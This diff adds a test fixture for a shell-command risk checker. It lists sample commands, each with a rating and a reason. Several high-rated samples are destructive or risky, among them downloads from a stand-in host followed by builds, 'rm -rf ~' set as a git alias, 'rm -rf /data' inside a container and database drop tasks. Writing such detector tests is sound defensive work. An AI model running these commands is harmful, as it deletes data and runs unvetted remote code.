+
+@@ medium own-curl-near | no listed sign
+curl -fsS "http://localhost:$PORT/health"
+
+@@ high own-curl-open | `curl` is told what to do by something that the text does not hold
+curl -fsS "https://a.example/$X"
+
+@@ medium own-source-then-build | does not read: cargo build
+. ./lib.sh
+cd build && cargo build
+
+@@ high own-source-loses-folder | a file that is read into the text is not read
+. ./gone.sh; rm -rf build
+
+@@ high own-source-pushes | `git push` changes something on another machine
+. ./deploy.sh
+
+@@ medium own-source-by-place | no listed sign
+source "$(dirname "${BASH_SOURCE[0]}")/lib.sh"; echo "$A"
+
+@@ medium own-build-then-load | does not read: cargo build
+cargo build
+curl -fsSo build/data.json https://a.example
+
+@@ high own-loop-loads | it runs or builds something of the workspace after a download into it
+while true; do make; curl -fsSo a.mk https://a.example; done
+
+@@ medium own-load-to-temp | does not read: cargo build
+set -e; T=$(mktemp -d); curl -fsSo "$T/a.json" https://a.example; cargo build
+
+@@ high own-load-then-test | it runs or builds something of the workspace after a download into it
+curl -fsSo data.json https://a.example; cargo test
+
+@@ medium own-git-c-inside | no listed sign
+git -C src commit -m x
+
+@@ medium own-git-c-outside-reads | no listed sign
+git -C ../../other log
+
+@@ medium own-cd-outside-reads | no listed sign
+cd ../..; git status
+
+@@ medium own-system-program | no listed sign
+/usr/bin/git status
+
+@@ high own-other-program | a file outside the workspace that it runs is not read
+/tmp/tool x
+
+@@ medium own-make-clean | does not read: make
+make clean test
+
+@@ high own-make-reset | a task with such a name deletes something that is not seen to lie in a build or a temporary folder
+make db.reset
+
+@@ high own-npm-db-drop | a task with such a name deletes something that is not seen to lie in a build or a temporary folder
+npm run db:drop
+
+@@ high own-mise-deploy | a task with such a name changes something on another machine
+mise run release:x
+
+@@ medium own-fetch | no listed sign
+git fetch origin main
+
+@@ medium own-kill-one | no listed sign
+kill -9 123
+
+@@ medium own-chmod-x | no listed sign
+chmod +x fine.sh
+
+@@ medium own-sum | no listed sign
+((n += 1)); (( n > 3 )) && echo a
+
+@@ medium own-brackets | no listed sign
+[ "$X" = "[" ] || test -v A
+
+@@ medium own-data-word | does not read: strange
+strange src/main.rs --in=./x.mjs
+
+@@ high own-strange-text | scripts/deploy.sh, line 2: `git push` changes something on another machine
+strange --run=./deploy.txt.sh ./deploy.sh
+
+@@ medium own-compose-down | no listed sign
+docker compose down --remove-orphans
+
+@@ high own-compose-down-v | `docker compose down -v` deletes something that is not seen to lie in a build or a temporary folder
+docker compose down -v
+
+@@ high own-docker-build-far | it runs what it downloads
+docker build https://a.example/x.git
+
+@@ medium own-rustup-show | no listed sign
+rustup show
+
+@@ medium own-man | no listed sign
+man ls
+
+@@ high own-exit-file | `git push` changes something on another machine
+./exit; git push
+
+@@ just medium own-another-recipe-writes | does not read: cargo build
+a:
+    cargo build
+b:
+    echo '[package]' > x/Cargo.toml
+
+@@ just high own-writes-and-then-builds | a file that the text writes and runs
+a: b
+    make
+b:
+    echo 'all:' >> Makefile
+
+@@ just high own-loads-and-then-builds | after a download into it
+a: b
+    make
+b:
+    curl -fsSo x.mk https://a.example
+
+@@ medium own-another-task-file | does not read: cargo build
+echo '{}' > build/package.json
+cargo build
+
+@@ medium own-pattern | does not read: strange
+strange '(a/b\.rs|c/d|/e/)' "${1:-x}"
+
+@@ high own-text-of-a-file | `git push` changes something
+strange 'cd . && ./deploy.sh'
+
+@@ medium mix-own-task | does not read: mix
+mix quality.check --threshold 85 --format json
+
+@@ medium mix-compile | does not read: mix
+if ! mix compile --return-errors; then exit 1; fi
+
+@@ medium mix-migrate | does not read: mix
+mix ecto.migrate --quiet
+
+@@ high mix-reset | a task with such a name
+mix ecto.reset --quiet
+
+@@ high mix-own-deploy | a task with such a name changes something on another machine
+mix site.deploy --quiet
+
+@@ high mix-publish | changes something on another machine
+mix hex.publish --yes
+
+@@ high mix-eval | `mix` is called in a way that weapon does not know
+mix run --eval 'System.cmd("x", [])'
+
+@@ high mix-path | `mix` is called in a way that weapon does not know
+mix --config ../x.exs test
+
+@@ medium git-config-read | no listed sign
+p=$(git config core.hooksPath || echo none); echo "$p"
+
+@@ high git-config-hooks | `git` is called in a way that weapon does not know
+git config core.hooksPath .githooks
+
+@@ high git-config-alias | `git` is called in a way that weapon does not know
+git config alias.x '!rm -rf ~'
+
+@@ medium git-config-user | no listed sign
+git config user.name ci && git config user.email ci@example.org
+
+@@ medium cargo-audit | does not read: cargo
+cargo audit && cargo outdated
+
+@@ medium docker-stop | no listed sign
+docker stop web
+
+@@ high docker-exec-rm | deletes something
+docker exec -it web rm -rf /data
+
+@@ high mix-rollback | a task with such a name deletes something
+mix ecto.rollback --all
